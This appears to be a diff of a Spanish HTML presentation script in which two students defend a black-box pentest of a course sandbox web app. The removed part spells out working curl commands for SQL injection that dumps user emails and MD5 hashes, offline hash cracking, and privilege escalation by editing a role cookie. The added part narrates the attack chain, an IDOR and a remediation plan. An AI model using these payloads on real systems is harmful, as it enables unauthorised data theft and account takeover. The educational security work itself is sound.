     </div>
 
-    <!-- ================= DANIEL ================= -->
-    <div class="person dani">
-      <div class="person-head">
-        <div class="avatar">D</div>
-        <div><div class="nm">Daniel Saborio</div><div class="rl">Técnico · opera la terminal · explotación</div></div>
+    <!-- ESCENA 1 -->
+    <article class="scene ale" data-owner="ale">
+      <div class="scene-head">
+        <span class="sc-num">ESCENA 1</span>
+        <span class="sc-time">0:00 – 1:45</span>
+        <span class="sc-title">Apertura, Contexto de Caja Negra y Reglas de Engagement</span>
+        <span class="who ale">Alejandro</span>
       </div>
-      <div class="person-body">
-
-        <div class="moment">
-          <div class="mh"><span class="clk">1:30–3:00</span><span class="mt">Metodología, stack y postura (en el resumen)</span></div>
-          <p class="say">Seguimos las 7 fases de <em>PTES</em> como proceso y la <em>OWASP WSTG 4.2</em> para probar, clasificando con el <em>OWASP Top 10 de 2025</em>. En el reconocimiento identificamos el stack: un proxy <em>nginx</em> frente a una aplicación <em>Next.js</em> con Server Actions, sobre <em>PostgreSQL</em>. La postura final es <em>CRÍTICA</em>: confirmamos <em>6 vulnerabilidades en 5 categorías distintas</em>, y se encadenan — de atacante anónimo a administrador en minutos. Lo demuestro ahora.</p>
-          <p class="mini"><b>Mostrás:</b> la matriz de hallazgos (§9 del informe técnico) y señalás la fila roja VULN-01 (9.1).</p>
-        </div>
-
-        <div class="moment">
-          <div class="mh"><span class="clk">3:00–7:00</span><span class="mt">Demo — Acto 1: de anónimo a administrador</span></div>
-
-          <div class="do">
-            <div class="lbl"><span class="vln">VULN-06 · A02</span> Paso 1 — La API me muestra su propia consulta SQL</div>
-            <pre class="term"><span class="p">$</span> curl -sk "$B/api/products?q=Web" | head -c 300
-{<span class="w">"query":"SELECT id, name, kind, price, tax_rate FROM products WHERE name ILIKE '%Web%' ..."</span>,"rows":[...]}</pre>
-            <div class="exp">
-              <div class="row"><div class="k donde">Dónde</div><div class="v">En <b>tu</b> terminal (la máquina atacante), contra el endpoint público <code>/api/products</code> de YogurJS. <b>Sin login</b>: es el buscador de productos que cualquiera puede llamar.</div></div>
-              <div class="row"><div class="k como">Cómo</div><div class="v"><code>curl</code> hace una petición HTTP <b>GET</b>. <code>-s</code> oculta la barra de progreso; <code>-k</code> acepta el certificado TLS sin validarlo (para que no corte por el HTTPS); <code>$B</code> es la variable con la URL base que pegaste al montar. <code>?q=Web</code> es el término de búsqueda. <code>| head -c 300</code> recorta la respuesta a 300 caracteres para que quepa en pantalla.</div></div>
-              <div class="row"><div class="k porque">Por qué</div><div class="v">La API responde un JSON que <b>incluye el campo <code>"query"</code> con la sentencia SQL completa</b> que ejecutó el servidor. Eso es la <b>VULN-06</b> (eco de la consulta). No debería mostrarse nunca: me revela las columnas y dónde se mete mi texto → me dice exactamente <b>dónde y cómo inyectar</b> en el paso siguiente.</div></div>
-            </div>
-            <p class="mini say-line"><b>Digo:</b> «Me devuelve la consulta por dentro: me dice dónde y cómo inyectar.»</p>
+      <div class="scene-body">
+        <div class="cue-grid">
+          <div class="cue">
+            <div class="clbl">🖥️ Qué mostrar en pantalla</div>
+            <b>1)</b> Portada del Informe Ejecutivo o <code>README.md</code>.<br/>
+            <b>2)</b> Ventana del navegador abierta en <code>https://yogurjs.iti922.tusandbox.com/login</code> mostrando el candado TLS válido.
           </div>
-
-          <div class="do">
-            <div class="lbl"><span class="vln">VULN-01 · A05</span> Paso 2 — Inyecto UNION y leo motor, base y usuario</div>
-            <pre class="term"><span class="p">$</span> curl -skG "$B/api/products" --data-urlencode \
-  "q=zzz%' UNION SELECT 1, version()||' | db='||current_database()||' | user='||current_user, NULL,NULL,NULL -- -"
-<span class="o">"name":"PostgreSQL 17.12 ... | db=yogur | user=yogur"</span></pre>
-            <div class="exp">
-              <div class="row"><div class="k donde">Dónde</div><div class="v">Mismo endpoint <code>/api/products</code>, misma terminal, <b>todavía sin login</b>. Ahora en vez de buscar un producto real, mando un payload en el parámetro <code>q</code>.</div></div>
-              <div class="row"><div class="k como">Cómo</div><div class="v"><code>-G</code> fuerza a que los datos de <code>--data-urlencode</code> viajen en la URL como GET; <code>--data-urlencode</code> codifica el payload (espacios, comillas) para que llegue intacto. El payload por partes: <code>zzz%'</code> <b>cierra la cadena de texto</b> que la app tenía abierta (la <code>'</code> cierra la comilla); <code>UNION SELECT …</code> pega una <b>segunda consulta</b> a la original; pongo <b>5 columnas</b> porque la consulta original tiene 5 (lo vi en el paso 1) — tienen que coincidir o falla; en la 2.ª columna pido <code>version()</code>, <code>current_database()</code> y <code>current_user</code>, el resto las relleno con <code>NULL</code>; <code>-- -</code> comenta y anula el resto de la consulta original para que no estorbe.</div></div>
-              <div class="row"><div class="k porque">Por qué</div><div class="v">La app <b>concatena mi texto directo en el SQL sin parametrizar</b> (<b>VULN-01</b>), así que mi <code>UNION</code> se ejecuta como parte de su consulta. Resultado: me confirma motor (<b>PostgreSQL 17.12</b>), base (<code>yogur</code>) y usuario (<code>yogur</code>) — ya tengo ejecución de SQL arbitrario como anónimo.</div></div>
-            </div>
-            <p class="mini say-line"><b>Digo:</b> «Sin login ya ejecuto SQL arbitrario. La consulta tiene 5 columnas; uso la 2.ª.»</p>
-          </div>
-
-          <div class="do">
-            <div class="lbl"><span class="vln">VULN-01 · A05</span> Paso 3 — Vuelco la tabla users (correos, roles, hashes)</div>
-            <pre class="term"><span class="p">$</span> curl -skG "$B/api/products" --data-urlencode \
-  "q=zzz%' UNION SELECT 99, name||' &lt;'||email||'&gt; role='||role||' :: '||password_hash, NULL,NULL,NULL FROM users -- -"
-<span class="o">"Ana Admin &lt;admin@yogur.test&gt; role=admin :: 21232f297a57a5a743894a0e4a801fc3"</span>
-<span class="o">"Vera Viewer &lt;viewer@yogur.test&gt; role=viewer :: 4b2a1529867b8d697685b1722ccd0149"</span></pre>
-            <div class="exp">
-              <div class="row"><div class="k donde">Dónde</div><div class="v">Idéntico al paso 2 (mismo endpoint, mismo <code>UNION</code>), solo cambio <b>qué</b> leo y <b>de qué tabla</b>: añado <code>FROM users</code>.</div></div>
-              <div class="row"><div class="k como">Cómo</div><div class="v">En la 2.ª columna concateno (con <code>||</code>) varios campos de cada usuario en un solo texto: <code>name</code>, <code>email</code>, <code>role</code> y <code>password_hash</code>, para verlos juntos en la respuesta. El <code>FROM users</code> al final hace que el <code>UNION</code> lea la tabla de <b>usuarios</b> en lugar de productos.</div></div>
-              <div class="row"><div class="k porque">Por qué</div><div class="v">La misma inyección (<b>VULN-01</b>) no está limitada a <code>products</code>: con <code>UNION</code> puedo leer <b>cualquier tabla</b> de la base. Vuelco correos, roles y <b>hashes de contraseña</b> de todos los usuarios, sin autenticarme. Esos hashes alimentan el paso 4.</div></div>
-            </div>
-            <p class="mini say-line"><b>Digo:</b> «Tengo toda la tabla de usuarios: roles y hashes de contraseña, sin autenticarme.»</p>
-          </div>
-
-          <div class="do">
-            <div class="lbl"><span class="vln">VULN-04 · A04</span> Paso 4 — Los hashes son MD5 sin sal: caen al instante</div>
-            <pre class="term"><span class="p">$</span> echo -n admin | md5sum
-<span class="o">21232f297a57a5a743894a0e4a801fc3</span>  -   <span class="c"># idéntico al hash de Ana Admin → clave: "admin"</span></pre>
-            <div class="exp">
-              <div class="row"><div class="k donde">Dónde</div><div class="v"><b>En tu propia terminal, offline</b> — este paso <u>no toca la aplicación</u>. Es cálculo local sobre los hashes que ya saqué en el paso 3.</div></div>
-              <div class="row"><div class="k como">Cómo</div><div class="v"><code>echo -n admin</code> imprime el texto <code>admin</code> <b>sin salto de línea</b> (el <code>-n</code> es clave: un salto de más cambiaría el hash); el <code>|</code> lo pasa a <code>md5sum</code>, que calcula su hash MD5. Comparo el resultado con el hash que volqué de la BD.</div></div>
-              <div class="row"><div class="k porque">Por qué</div><div class="v">MD5 <b>sin sal</b> (<b>VULN-04</b>) siempre da el mismo hash para la misma contraseña, sin ninguna aleatoriedad. Así que basta probar palabras comunes (o una rainbow table) hasta que un hash coincida. <code>md5("admin")</code> da <b>exactamente</b> el hash de Ana Admin → su contraseña real es <code>admin</code>. Un algoritmo lento y con sal (bcrypt/Argon2) haría esto inviable.</div></div>
-            </div>
-            <p class="mini say-line"><b>Digo:</b> «MD5 sin sal está roto: ya tengo las contraseñas reales, la del admin (<code>admin</code>) y la del viewer (<code>viewer</code>).»</p>
-          </div>
-
-          <div class="do">
-            <div class="lbl"><span class="vln">VULN-02 · A01</span> Paso 5 — Y ni con eso: un viewer se hace admin cambiando una cookie</div>
-            <pre class="term"><span class="c"># Entro como viewer (su clave salió del crackeo) y guardo SU sesión</span>
-<span class="p">$</span> TOK=$(curl -skX POST "$B/api/login" -H 'Content-Type: application/json' \
-  -d '{"email":"viewer@yogur.test","password":"viewer"}' | grep -oE '"token":"[^"]+"' | cut -d'"' -f4)
-<span class="c"># Misma sesión; cambio SOLO la cookie role:</span>
-<span class="p">$</span> curl -sk -o /dev/null -w 'role=viewer -> %{http_code}\n' --cookie "session=$TOK; role=viewer" "$B/users"
-<span class="o">role=viewer -> 307</span>   <span class="c"># denegado</span>
-<span class="p">$</span> curl -sk -o /dev/null -w 'role=admin  -> %{http_code}\n' --cookie "session=$TOK; role=admin" "$B/users"
-<span class="o">role=admin  -> 200</span>   <span class="c"># ← entro al panel de administración</span></pre>
-            <div class="exp">
-              <div class="row"><div class="k donde">Dónde</div><div class="v">Contra <code>/users</code>, el panel de administración. Me logueo con la cuenta de <b>menor privilegio</b> (<code>viewer</code>, cuya clave saqué en el Paso 4) y manipulo la cookie <code>role</code>, que la app guarda en <b>texto plano y sin firma</b>.</div></div>
-              <div class="row"><div class="k como">Cómo</div><div class="v">Primero un <code>POST</code> a <code>/api/login</code> me devuelve el token de sesión; lo guardo en la variable <code>TOK</code> (el <code>grep</code>/<code>cut</code> solo extrae el valor del campo <code>token</code>). Luego pido <code>/users</code> <b>dos veces con la misma sesión</b>, cambiando únicamente la cookie <code>role</code>: una vez <code>role=viewer</code> y otra <code>role=admin</code>. <code>-w '%{http_code}'</code> imprime solo el código HTTP para ver la diferencia de un vistazo.</div></div>
-              <div class="row"><div class="k porque">Por qué</div><div class="v">El servidor <b>confía en la cookie <code>role</code> que manda el cliente</b> en lugar de derivar el rol desde la sesión (<b>VULN-02</b>). Por eso la <b>misma</b> sesión de viewer es rechazada (<code>307</code>) o aceptada como admin (<code>200</code>) según lo que yo ponga en esa cookie. Es escalada de privilegios: ni siquiera necesito la contraseña del admin, basta con editar un texto.</div></div>
-            </div>
-            <p class="mini say-line"><b>Digo:</b> «La misma sesión de viewer: con <code>role=viewer</code> me rebota (307), con <code>role=admin</code> entro al panel (200). El rol lo decide una cookie que yo controlo. Alejandro sigue con el impacto.»</p>
+          <div class="cue">
+            <div class="clbl">🎯 Qué debe quedar claro</div>
+            Trabajo 100% caja negra (sin código, sin credenciales iniciales, sin acceso al servidor), respeto estricto al alcance y pruebas de solo lectura.
           </div>
         </div>
 
-        <div class="qbox">
-          <div class="qt">Preguntas que respondo yo (Daniel)</div>
-          <div class="qi"><span class="q">¿Por qué CVSS 9.1 a la SQLi?</span> <span class="a">Vector <code>AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:N</code>: por red, baja complejidad, sin privilegios, lee toda la base (C e I altas). No puntúo disponibilidad (DoS fuera de alcance).</span></div>
-          <div class="qi"><span class="q">¿Cómo hallaron los endpoints sin código?</span> <span class="a">Leyendo los bundles JS de <code>/_next/static/chunks/*.js</code> (ahí aparecen las rutas <code>/api/*</code> y el id de la Server Action de login), las cabeceras HTTP (Nmap), el tráfico capturado en ZAP y las DevTools, más enumeración manual. Todo quedó en la bitácora.</span></div>
-          <div class="qi"><span class="q">¿Cómo usaron ZAP, la herramienta obligatoria?</span> <span class="a">Como <b>proxy interceptor</b>: enrutamos las peticiones por ZAP (<code>127.0.0.1:8080</code>), que registró y permitió reenviar cada una viendo la petición cruda. La sesión con las 6 vulnerabilidades está exportada en <code>evidencias/burp_zap/yogurjs.session</code>, con <code>reporte_zap.html</code>.</span></div>
-          <div class="qi"><span class="q">¿Por qué VULN-04 es de complejidad Alta (AC:H)?</span> <span class="a">Porque depende de obtener antes los hashes (se encadena con la SQLi); no es explotable por sí solo.</span></div>
-          <div class="qi"><span class="q">¿No serán falsos positivos de un escáner?</span> <span class="a">No: cada hallazgo lo explotamos manualmente y es reproducible con <code>poc_all.sh</code>. Lo acaban de ver en vivo.</span></div>
+        <div class="turn ale">
+          <div class="turn-h">🎙️ Alejandro habla</div>
+          <p class="say">«Hola, profesor y compañeros. Somos <em>Alejandro Cordero</em> y <em>Daniel Saborio</em>, y en este video presentamos la defensa de nuestra auditoría de seguridad mediante <em>pentesting de caja negra</em> sobre la aplicación <em>YogurJS</em>, una plataforma web de facturación y gestión administrativa con roles de usuario orientada a pequeñas empresas.<br/><br/>
+          Actuamos como un equipo de consultores externos: partimos únicamente con la URL autorizada, <em>yogurjs.iti922.tusandbox.com</em>, y su giro de negocio. <em>No tuvimos acceso al código fuente, ni al servidor, ni a credenciales iniciales</em>.<br/><br/>
+          En la fase de <em>Pre-engagement</em> definimos reglas estrictas: evaluamos únicamente el subdominio de YogurJS en la caja negra local <em>192.168.56.80</em>, dejando totalmente fuera de alcance las otras siete aplicaciones, el proxy inverso, Docker y el sistema operativo. Además, todas las pruebas de concepto que van a ver son de <em>solo lectura</em> y no destructivas, respetando el contrato ético del curso.<br/><br/>
+          Le paso la palabra a Daniel para explicar la metodología, las herramientas y la postura de seguridad que encontramos.»</p>
         </div>
+
+        <div class="rubric-tag">✅ <b>Rúbrica cubierta:</b> Criterio 1 (Alcance y reglas de engagement) · Criterio 7 (Resumen 3 min y equilibrio entre integrantes).</div>
       </div>
+    </article>
+
+    <!-- ESCENA 2 -->
+    <article class="scene dani" data-owner="dani">
+      <div class="scene-head">
+        <span class="sc-num">ESCENA 2</span>
+        <span class="sc-time">1:45 – 3:30</span>
+        <span class="sc-title">Metodología PTES/WSTG, Herramientas y Postura General</span>
+        <span class="who dani">Daniel</span>
+      </div>
+      <div class="scene-body">
+        <div class="cue-grid">
+          <div class="cue">
+            <div class="clbl">🖥️ Qué mostrar en pantalla</div>
+            <b>1)</b> Matriz consolidada de hallazgos (§9 del Informe Técnico) y Semáforo Rojo del Informe Ejecutivo.<br/>
+            <b>2)</b> Abrir brevemente <code>evidencias/burp_zap/reporte_zap.html</code> y <code>bitacora/lab_notebook.md</code>.
+          </div>
+          <div class="cue">
+            <div class="clbl">🎯 Qué debe quedar claro</div>
+            7 fases PTES, WSTG v4.2, OWASP Top 10:2025, CWE/CVSS v3.1, uso real de Nmap + DevTools + OWASP ZAP (sesión exportada) y 6 hallazgos en 5 categorías.
+          </div>
+        </div>
+
+        <div class="turn dani">
+          <div class="turn-h">🎙️ Daniel habla</div>
+          <p class="say">«Gracias, Alejandro. Seguimos ordenadamente las <em>7 fases de PTES</em> como marco de proceso, ejecutando las pruebas con la guía <em>OWASP WSTG v4.2</em> y clasificando cada hallazgo contra el <em>OWASP Top 10 de 2025</em>, su identificador <em>CWE</em> y su puntaje <em>CVSS v3.1</em>.<br/><br/>
+          Como herramientas obligatorias utilizamos <em>Nmap</em> para reconocimiento de puertos y cabeceras, las <em>DevTools del navegador</em> para inspeccionar cookies y bundles JavaScript, y <em>OWASP ZAP</em> como proxy interceptor —cuya sesión exportada y reporte HTML están guardados en <code>evidencias/burp_zap/</code>—. Cada hallazgo fue confirmado manualmente, sin depender de falsos positivos de escáneres, y quedó documentado cronológicamente en nuestra bitácora y repositorio Git.<br/><br/>
+          El resultado es una <em>postura de seguridad CRÍTICA (Semáforo Rojo)</em>: confirmamos <em>6 vulnerabilidades reales en 5 categorías distintas</em> del OWASP Top 10:2025 —una crítica, dos altas y tres medias— que además se <em>encadenan</em> para pasar de usuario anónimo a administrador total en menos de diez minutos. Pasemos ahora a la demostración en vivo sobre la caja negra.»</p>
+        </div>
+
+        <div class="rubric-tag">✅ <b>Rúbrica cubierta:</b> Criterio 1 (Metodología, herramientas, ZAP, bitácora) · Criterio 3 (6 hallazgos / 5 categorías).</div>
+      </div>
+    </article>
+
+    <!-- ESCENA 3 -->
+    <article class="scene dani" data-owner="dani">
+      <div class="scene-head">
+        <span class="sc-num">ESCENA 3</span>
+        <span class="sc-time">3:30 – 5:00</span>
+        <span class="sc-title">Demo Parte 1: Caja Activa, Reconocimiento y Superficie de Ataque</span>
+        <span class="who dani">Daniel</span>
+      </div>
+      <div class="scene-body">
+        <div class="cue-grid">
+          <div class="cue">
+            <div class="clbl">🖥️ Qué mostrar en pantalla</div>
+            <b>1)</b> Terminal grande (letra ≥ 18 pt): mostrar estado de la caja y verificación HTTP 200.<br/>
+            <b>2)</b> Mostrar salida de <code>nmap_scan.txt</code> (o correr Nmap en vivo) + pestaña Red de Firefox (chunks JS).
+          </div>
+          <div class="cue">
+            <div class="clbl">🎯 Qué debe quedar claro</div>
+            Cómo descubrieron el stack (<code>nginx</code> + <code>Next.js</code> + RSC/Turbopack) y las rutas <code>/api/products</code>, <code>/api/invoices/{id}</code>, <code>/api/login</code> y <code>/users</code> <b>sin ver el código fuente</b>.
+          </div>
+        </div>
+
+        <div class="action-box">
+<span class="c"># En pantalla: comprobar caja activa y reconocimiento</span>
+<span class="p">$</span> vagrant status
+<span class="p">$</span> curl -sk -o /dev/null -w 'HTTP %{http_code}\n' https://yogurjs.iti922.tusandbox.com/login
+<span class="o">HTTP 200</span>
+<span class="p">$</span> head -n 35 evidencias/tool_outputs/nmap_scan.txt
+        </div>
+
+        <div class="turn dani">
+          <div class="turn-h">🎙️ Daniel habla mientras muestra la terminal y Firefox</div>
+          <p class="say">«Primero confirmamos que la caja negra está recién levantada y respondiendo con <em>HTTP 200</em> en <code>yogurjs.iti922.tusandbox.com</code>.<br/><br/>
+          En la fase de <em>Intelligence Gathering</em>, Nmap nos reveló el proxy inverso <em>nginx</em> en puertos 80 y 443 con certificado válido de Let's Encrypt, y la cabecera <code>X-Powered-By: Next.js</code> junto con cabeceras de React Server Components.<br/><br/>
+          Sin tener código fuente, ¿cómo supimos qué endpoints existían? Inspeccionando con DevTools los bundles públicos de JavaScript en <code>/_next/static/chunks/</code>. Ahí aparecieron las rutas <code>/dashboard</code>, <code>/users</code> y las APIs <code>/api/products</code>, <code>/api/invoices/{id}</code> y <code>/api/login</code>. Con ese mapa armamos nuestro modelado de amenazas y pasamos a probar cada punto de entrada.»</p>
+        </div>
+
+        <div class="rubric-tag">✅ <b>Rúbrica cubierta:</b> Criterio 2 (Reconocimiento y mapa de aplicación en caja negra) · Criterio 7 (Demo en caja levantada).</div>
+      </div>
+    </article>
+
+    <!-- ESCENA 4 -->
+    <article class="scene dani" data-owner="dani">
+      <div class="scene-head">
+        <span class="sc-num">ESCENA 4</span>
+        <span class="sc-time">5:00 – 7:45</span>
+        <span class="sc-title">Demo Parte 2: Cadena de Ataque (Eslabones 1 a 3 — VULN-06 → VULN-01 → VULN-04)</span>
+        <span class="who dani">Daniel</span>
+      </div>
+      <div class="scene-body">
+        <div class="cue-grid">
+          <div class="cue">
+            <div class="clbl">🖥️ Qué mostrar en pantalla</div>
+            <b>1)</b> Abrir en el navegador <code>/api/products?q=Web</code> (se ve claro el campo <code>"query"</code>).<br/>
+            <b>2)</b> En la terminal, ejecutar el script reproducible <code>bash evidencias/poc_scripts/poc_all.sh</code> (o ir paso a paso mostrando la salida de cada bloque).
+          </div>
+          <div class="cue">
+            <div class="clbl">🎯 Qué debe quedar claro</div>
+            Cómo <b>VULN-06</b> (A02, CVSS 5.3) facilita <b>VULN-01</b> (A05, CVSS 9.1), que permite leer PostgreSQL 17.12 y la tabla <code>users</code>, y cómo <b>VULN-04</b> (A04, CVSS 5.9) permite recuperar las credenciales reales por usar MD5 sin sal.
+          </div>
+        </div>
+
+        <div class="action-box">
+<span class="c"># Ejecutar el PoC consolidado de solo lectura sobre la caja en vivo:</span>
+<span class="p">$</span> bash evidencias/poc_scripts/poc_all.sh
+
+<span class="c"># Ir señalando en la salida en vivo cada bloque mientras se explica:</span>
+<span class="w">1) VULN-06 (A02):</span> campo "query" muestra la consulta SQL completa (5 columnas).
+<span class="w">2) VULN-01 (A05):</span> confirmación de PostgreSQL 17.12, base yogur, y lectura de tabla users.
+<span class="w">3) VULN-04 (A04):</span> verificación offline de que los hashes corresponden a MD5 sin sal.
+        </div>
+
+        <div class="turn dani">
+          <div class="turn-h">🎙️ Daniel habla (narrando los 3 primeros eslabones)</div>
+          <p class="say">«Ahora ejecutamos en vivo nuestra cadena de ataque, empezando <em>completamente anónimos, sin haber iniciado sesión</em>.<br/><br/>
+          <b>Eslabón 1 — VULN-06 (A02, Seguridad por Mala Configuración, CVSS 5.3):</b> al consultar el buscador público <code>/api/products?q=Web</code>, la API nos devuelve un campo llamado <code>"query"</code> con la <em>sentencia SQL completa</em> que ejecutó el servidor. Eso no solo expone la estructura de la tabla y sus 5 columnas, sino que nos confirma exactamente dónde se inserta nuestra entrada.<br/><br/>
+          <b>Eslabón 2 — VULN-01 (A05, Inyección SQL, CVSS 9.1 Crítica):</b> como el parámetro <code>q</code> se concatena directamente sin parametrización, al enviar una consulta combinada con las mismas 5 columnas logramos ejecutar SQL arbitrario sin autenticación. Aquí vemos en vivo la versión del motor —<em>PostgreSQL 17.12</em>, base <code>yogur</code>— y en el siguiente bloque leemos la tabla <code>users</code> completa: los tres usuarios del sistema con sus correos, roles y sus hashes de contraseña.<br/><br/>
+          <b>Eslabón 3 — VULN-04 (A04, Fallas Criptográficas, CVSS 5.9):</b> al analizar esos hashes offline confirmamos que están almacenados con <em>MD5 sin sal</em>, un algoritmo rápido y obsoleto. Con una verificación local instantánea recuperamos las contraseñas en texto claro de los tres roles: administrador, contador y viewer.<br/><br/>
+          Con esto ya tenemos acceso completo, pero el problema de autorización es todavía más grave. Veamos el siguiente paso.»</p>
+        </div>
+
+        <div class="rubric-tag">✅ <b>Rúbrica cubierta:</b> Criterio 3 (Explotación reproducible en vivo de múltiples categorías) · Criterio 4 (Cadena de ataque).</div>
+      </div>
+    </article>
+
+    <!-- ESCENA 5 -->
+    <article class="scene both" data-owner="both">
+      <div class="scene-head">
+        <span class="sc-num">ESCENA 5</span>
+        <span class="sc-time">7:45 – 9:45</span>
+        <span class="sc-title">Demo Parte 3: Fallas de Autenticación y Escalada de Privilegios (VULN-05 y VULN-02)</span>
+        <span class="who both">Daniel + Alejandro</span>
+      </div>
+      <div class="scene-body">
+        <div class="cue-grid">
+          <div class="cue">
+            <div class="clbl">🖥️ Qué mostrar en pantalla</div>
+            <b>1)</b> En la salida de <code>poc_all.sh</code>: bloque de <b>VULN-05</b> (enumeración en <code>/api/login</code> y fuga del campo <code>password_hash</code>) y bloque de <b>VULN-02</b> (<code>307</code> con <code>role=viewer</code> vs <code>200</code> con <code>role=admin</code>).<br/>
+            <b>2)</b> En Firefox DevTools (Almacenamiento → Cookies): mostrar la cookie <code>role</code> en texto plano sin <code>HttpOnly</code> y el panel <code>/users</code> cargado como <em>Vera Viewer (admin)</em>.
+          </div>
+          <div class="cue">
+            <div class="clbl">🎯 Qué debe quedar claro</div>
+            <b>VULN-05</b> (A07, CVSS 5.3) + <b>VULN-02</b> (A01, CVSS 8.1): ni siquiera se necesita la clave del admin para escalar privilegios porque el servidor confía en una cookie editable del cliente.
+          </div>
+        </div>
+
+        <div class="turn dani">
+          <div class="turn-h">🎙️ Daniel explica VULN-05 y demuestra VULN-02 en DevTools/Terminal</div>
+          <p class="say">«Al probar el endpoint <code>POST /api/login</code> encontramos <em>VULN-05 (A07, Fallas de Autenticación, CVSS 5.3)</em> por partida doble: primero, distingue entre <code>"No such user"</code> y <code>"Wrong password"</code>, permitiendo enumerar correos válidos; y segundo, en un login exitoso devuelve el propio <code>password_hash</code> dentro del JSON.<br/><br/>
+          Pero observen <em>VULN-02 (A01, Control de Acceso Roto, CVSS 8.1 Alta)</em>: al iniciar sesión con la cuenta de menor privilegio, <em>Vera Viewer</em>, la aplicación emite dos cookies: <code>session</code> con <code>HttpOnly</code> y una segunda cookie <code>role</code> en <em>texto plano y sin firma</em>. Cuando solicitamos el panel administrativo <code>/users</code> con <code>role=viewer</code>, el servidor responde <em>307</em> denegando el acceso. Sin embargo, usando <em>exactamente la misma sesión de viewer</em> y cambiando únicamente la cookie a <code>role=admin</code>, el servidor responde <em>200 OK</em> y nos entrega el panel completo de administración de usuarios. El modelo RBAC está completamente roto.»</p>
+        </div>
+
+        <div class="turn ale">
+          <div class="turn-h">🎙️ Alejandro conecta con el impacto técnico-operativo</div>
+          <p class="say">«Exacto, y fíjense en lo crítico de esto: incluso si un atacante nunca hubiera encontrado la inyección SQL, cualquier empleado o usuario interno con un rol de solo lectura puede convertirse en administrador en dos segundos desde las herramientas del navegador, pudiendo crear, editar o deshabilitar cuentas a voluntad. Ahora voy a mostrar el sexto hallazgo, que ni siquiera requiere sesión.»</p>
+        </div>
+
+        <div class="rubric-tag">✅ <b>Rúbrica cubierta:</b> Criterio 3 y 4 (Escalada de privilegios vertical y post-explotación) · Criterio 7 (Interacción fluida entre ambos).</div>
+      </div>
+    </article>
+
+    <!-- ESCENA 6 -->
+    <article class="scene ale" data-owner="ale">
+      <div class="scene-head">
+        <span class="sc-num">ESCENA 6</span>
+        <span class="sc-time">9:45 – 11:30</span>
+        <span class="sc-title">Demo Parte 4: Exposición de Facturas sin Autenticación (VULN-03 — IDOR)</span>
+        <span class="who ale">Alejandro</span>
+      </div>
+      <div class="scene-body">
+        <div class="cue-grid">
+          <div class="cue">
+            <div class="clbl">🖥️ Qué mostrar en pantalla</div>
+            <b>1)</b> En la terminal (o en una ventana privada sin sesión de Firefox): abrir <code>https://yogurjs.iti922.tusandbox.com/api/invoices/1</code> y cambiar el número a <code>/2</code>, <code>/3</code>.<br/>
+            <b>2)</b> Mostrar la salida de facturas 1 a 5 (Soda La Esquina, Ferretería El Clavo, Café Volcán, Tico Tours, Librería Central).
+          </div>
+          <div class="cue">
+            <div class="clbl">🎯 Qué debe quedar claro</div>
+            <b>VULN-03</b> (A01, CWE-639, CVSS 7.5 Alta): IDOR + ausencia de autenticación en un recurso financiero crítico con IDs secuenciales.
+          </div>
+        </div>
+
+        <div class="turn ale">
+          <div class="turn-h">🎙️ Alejandro demuestra VULN-03 y cierra la demo en vivo</div>
+          <p class="say">«Para cerrar la demostración en vivo, volvemos a actuar como un usuario <em>totalmente anónimo</em>, sin cookies ni sesión. Al consultar directamente <code>/api/invoices/1</code>, <code>/2</code>, <code>/3</code> hasta la <code>5</code>, la API devuelve sin restricción las facturas de todos los clientes: nombres comerciales, montos, impuestos y detalle de ítems.<br/><br/>
+          Esto es <em>VULN-03 (A01, CWE-639, CVSS 7.5 Alta)</em>: una combinación de falta de autenticación y referencia directa insegura a objetos (<em>IDOR</em>) con identificadores secuenciales predecibles.<br/><br/>
+          Con esto demostramos en vivo sobre la caja negra las <em>6 vulnerabilidades en 5 categorías OWASP Top 10:2025</em> y la cadena completa de compromiso.»</p>
+        </div>
+
+        <div class="rubric-tag">✅ <b>Rúbrica cubierta:</b> Criterio 3 (Demostración en vivo impecable) · Criterio 7 (Ambos demuestran dominio técnico en la demo).</div>
+      </div>
+    </article>
+
+    <!-- ESCENA 7 -->
+    <article class="scene ale" data-owner="ale">
+      <div class="scene-head">
+        <span class="sc-num">ESCENA 7</span>
+        <span class="sc-time">11:30 – 13:15</span>
+        <span class="sc-title">Traducción al Negocio y Plan de Remediación Priorizado</span>
+        <span class="who ale">Alejandro</span>
+      </div>
+      <div class="scene-body">
+        <div class="cue-grid">
+          <div class="cue">
+            <div class="clbl">🖥️ Qué mostrar en pantalla</div>
+            <b>Informe Ejecutivo:</b> Semáforo de postura, Matriz Probabilidad × Impacto, los 5 riesgos de negocio y el Plan de Acción en 3 fases.
+          </div>
+          <div class="cue">
+            <div class="clbl">🎯 Qué debe quedar claro</div>
+            Impacto financiero, reputacional, legal (Ley N.° 8968 / PRODHAB) y operacional; diferencia entre contención rápida (workaround) y solución permanente.
+          </div>
+        </div>
+
+        <div class="turn ale">
+          <div class="turn-h">🎙️ Alejandro explica el enfoque ejecutivo</div>
+          <p class="say">«En el <em>Informe Ejecutivo</em> tradujimos estos 6 hallazgos técnicos a <em>5 riesgos claros para la alta gerencia</em>, sin jerga innecesaria:<br/><br/>
+          En términos de negocio, la exposición de la base de datos de clientes, sus cédulas jurídicas y su facturación representa un <em>impacto legal directo bajo la Ley N.° 8968 de Protección de Datos Personales en Costa Rica</em> ante la PRODHAB, además de riesgo de <em>fraude contable</em> si alguien altera registros como administrador, y una pérdida severa de confianza para las pymes que usan YogurJS.<br/><br/>
+          La buena noticia es que la remediación priorizada es viable y de bajo a medio esfuerzo. Propusimos un plan en tres horizontes:<br/>
+          • <b>Prioridad P1 (0 a 72 horas — Contención y cierre crítico):</b> reemplazar la concatenación por <em>consultas parametrizadas</em> en <code>/api/products</code>, <em>eliminar la cookie <code>role</code></em> para derivar permisos solo en el servidor, y exigir sesión y verificación de propiedad en <code>/api/invoices/{id}</code>.<br/>
+          • <b>Prioridad P2 (1 a 2 semanas):</b> migrar el hashing de contraseñas a <em>Argon2 o bcrypt</em> con forzado de cambio de claves, unificar mensajes de error de login y remover <code>password_hash</code> de la respuesta.<br/>
+          • <b>Prioridad P3 (2 a 4 semanas):</b> deshabilitar la salida de depuración (<code>query</code>), ocultar cabeceras como <code>X-Powered-By</code> e integrar pruebas de seguridad automatizadas antes de cada despliegue.»</p>
+        </div>
+
+        <div class="rubric-tag">✅ <b>Rúbrica cubierta:</b> Criterio 4 (Remediación priorizada) · Criterio 5 y 6 (Enfoque de negocio y claridad ejecutiva).</div>
+      </div>
+    </article>
+
+    <!-- ESCENA 8 -->
+    <article class="scene both" data-owner="both">
+      <div class="scene-head">
